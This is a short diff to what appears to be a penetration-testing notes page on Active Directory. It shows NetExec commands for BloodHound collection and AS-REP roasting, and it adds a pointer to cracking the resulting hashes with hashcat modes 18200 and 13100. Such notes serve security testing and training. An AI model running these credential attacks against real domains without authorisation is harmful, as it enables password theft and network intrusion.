@@ -171,6 +171,8 @@ nxc ldap DC -u bob -p 'P@ss' --bloodhound --collection All --dns-server <DC_IP> 
 nxc ldap DC -u users.txt -p '' --asreproast asrep.txt      # no password needed for AS-REP
 ```
 
+Crack them → [[hashcat]] (`-m 18200` AS-REP · `-m 13100` Kerberoast).
+
 What to do with each result → [[0.5 exploitation]].
 
 ---
